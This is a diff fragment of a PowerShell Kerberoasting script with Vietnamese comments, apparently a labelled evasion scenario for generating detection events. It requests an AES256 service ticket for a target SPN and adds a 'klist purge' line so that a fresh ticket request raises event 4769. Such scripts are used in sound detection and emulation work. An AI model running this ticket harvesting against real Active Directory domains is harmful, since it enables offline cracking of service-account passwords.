@@ -26,6 +26,7 @@ Write-Host "[*] [SC2-2B EVASION] Kerberoast OpSec xin ve AES256 0x12 nham $Spn (
 Write-Host "    BAT DAU: $(Get-Date -Format 'o')" -ForegroundColor Yellow
 
 Add-Type -AssemblyName System.IdentityModel
+klist purge | Out-Null    # con ve cu trong cache thi khong co TGS-REQ moi -> khong co 4769
 try {
     # Xin ve TGS cho SPN. KDC cap AES256 (0x12) vi tai khoan ho tro AES.
     $token = New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $Spn
